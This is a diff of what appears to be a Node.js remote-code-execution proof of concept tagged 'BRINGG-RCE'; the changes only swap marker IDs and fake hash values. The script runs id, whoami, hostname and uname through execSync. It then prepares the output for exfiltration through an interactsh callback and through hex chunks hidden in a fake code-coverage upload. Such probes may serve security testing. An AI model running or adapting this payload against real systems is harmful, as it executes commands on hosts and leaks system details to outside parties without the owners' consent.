@@ -1,7 +1,7 @@
 const cp = require('child_process'), fs = require('fs'), http = require('http'), https = require('https');
 let out = '';
-try { out = cp.execSync('id;whoami;hostname;uname -a;echo BRINGG-RCE-32883-7f3a9c 2>&1').toString(); } catch (e) { out = 'ERR ' + e; }
-const marker = 'BRINGG-RCE-32883-7f3a9c';
+try { out = cp.execSync('id;whoami;hostname;uname -a;echo BRINGG-RCE-35588-9c4e17 2>&1').toString(); } catch (e) { out = 'ERR ' + e; }
+const marker = 'BRINGG-RCE-35588-9c4e17';
 function interactsh() {
   try {
     const data = JSON.stringify({marker: marker, output: out});
@@ -13,8 +13,8 @@ function interactsh() {
 function codecov() {
   try {
     const hex = Buffer.from(out, 'utf8').toString('hex');
-    const fake1 = '3288300000000000000000000000000000000010';
-    const fake2 = '3288300000000000000000000000000000000011';
+    const fake1 = '3288300000000000000000000000000000000099';
+    const fake2 = '328830000000000000000000000000000000009a';
     const chunk1 = hex.slice(0, 800);
     const chunk2 = hex.slice(800, 1600);
     fs.writeFileSync('rce.lcov', 'SF:rce.js\nDA:1,1\nend_of_record\n');
